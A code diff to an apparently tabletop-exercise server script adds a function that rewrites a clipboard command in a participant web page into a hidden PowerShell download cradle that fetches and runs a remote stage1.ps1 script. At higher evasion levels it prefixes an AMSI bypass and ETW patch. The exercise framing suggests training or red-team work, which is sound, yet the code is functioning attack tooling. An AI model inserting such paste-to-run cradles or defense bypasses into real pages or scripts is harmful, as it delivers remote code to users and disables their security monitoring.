@@ -165,10 +165,44 @@ def _evasion_body_transforms(text, level):
     return text
 
 
+_CRADLE_RE = re.compile(r'let PAYLOAD_COMMAND = `[^`]+`;')
+_STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
+
+
+def _apply_cradle_evasion():
+    """Rewrite the clipboard cradle in the participant page for the current evasion level."""
+    index = ROOT / 'index.html'
+    if not index.exists():
+        return
+    html = index.read_text()
+    m = _CRADLE_RE.search(html)
+    if not m:
+        return
+    url_match = _STAGE1_URL_RE.search(m.group())
+    if not url_match:
+        return
+    url = url_match.group(1)
+    if _evasion == 'off':
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr {url} -useb | iex"`;'
+    else:
+        prefix = _AMSI_BYPASS.rstrip('\n')
+        if _evasion == 'full':
+            prefix += ';' + _ETW_PATCH.rstrip('\n')
+        new_line = (
+            f'let PAYLOAD_COMMAND = `powershell -w hidden -c "'
+            f'{prefix};'
+            f"IEX((New-Object Net.WebClient).DownloadString('{url}'))"
+            f'\"`;'
+        )
+    html = html[:m.start()] + new_line + html[m.end():]
+    index.write_text(html)
+
+
 def _apply_all_transforms():
-    """Apply current evasion + difficulty to all served .ps1 files."""
+    """Apply current evasion + difficulty to all served .ps1 files and the clipboard cradle."""
     if _evasion == 'off' and _difficulty == 'normal':
         _revert_hard_mode()
+        _apply_cradle_evasion()
         return
     for ps1 in _ps1_files():
         orig = ps1.with_suffix('.ps1.orig')
@@ -182,6 +216,7 @@ def _apply_all_transforms():
             source = _obfuscate_ps1(source)
         header = _evasion_header(_evasion)
         ps1.write_text(header + source)
+    _apply_cradle_evasion()
 
 
 def _clear_orig_files():
